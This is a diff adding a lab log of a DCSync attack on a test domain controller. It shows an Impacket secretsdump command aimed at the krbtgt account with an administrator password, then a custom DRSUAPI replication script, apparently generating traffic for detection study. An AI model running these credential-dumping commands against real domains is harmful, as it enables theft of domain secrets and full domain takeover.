@@ -1,0 +1,20 @@
+[gen] waiting for DC 203.0.113.10 (LDAP 389 + SMB 445)
+[gen] DC reachable after 1s
+### DCSync: DRSUAPI DsGetNCChanges -just-dc-user krbtgt (default RPC packet privacy / sealed)
++ imp secretsdump -just-dc-user krbtgt LAB.TEST/Administrator:Passw0rd!Lab123@203.0.113.10
+  Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies 
+  
+  [*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+  [*] Using the DRSUAPI method to get NTDS.DIT secrets
+  [-] byte indices must be integers or slices, not str
+  [*] Something went wrong with the DRSUAPI approach. Try again with -use-vss parameter
+  [*] Cleaning up... 
+  (rc=0)
+-- direct IDL_DRSGetNCChanges (opnum 3), sealed, so the replication request itself is on the wire:
++ /opt/venv/bin/python3 /lab/drsuapi_getncchanges.py 203.0.113.10 LAB.TEST Administrator Passw0rd!Lab123 privacy
+  [drs] endpoint ncacn_ip_tcp:203.0.113.10[49153] auth privacy
+  [drs] DRSUAPI bind OK
+  [drs] DRSBind OK, handle acquired
+  [drs] DsGetNCChanges (opnum 3) replied
+  (rc=0)
+[gen] mode dcsync complete
